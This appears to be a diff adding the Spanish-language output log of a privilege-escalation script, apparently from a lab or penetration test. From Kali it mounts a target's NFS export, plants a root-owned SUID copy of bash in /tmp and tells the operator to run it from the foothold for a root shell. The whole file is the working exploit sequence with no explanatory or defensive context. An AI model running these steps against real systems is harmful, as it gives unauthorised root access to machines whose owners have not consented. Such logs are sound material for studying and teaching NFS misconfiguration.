@@ -1,0 +1,9 @@
+# Preparacion de la escalada desde Kali (root) — salida de escal_04_nfs_privesc.sh
+mount -t nfs -o nolock 192.168.56.101:/ /mnt/nfs_target
+cp -a /mnt/nfs_target/bin/bash /mnt/nfs_target/tmp/rootbash
+chown root:root /mnt/nfs_target/tmp/rootbash
+chmod 4755 /mnt/nfs_target/tmp/rootbash
+ls -l /mnt/nfs_target/tmp/rootbash
+-rwsr-xr-x 1 root root 725136 2026-12-11 17:20 /mnt/nfs_target/tmp/rootbash
+umount /mnt/nfs_target
+[+] /tmp/rootbash listo en el objetivo. Ejecutar desde el foothold: /tmp/rootbash -p
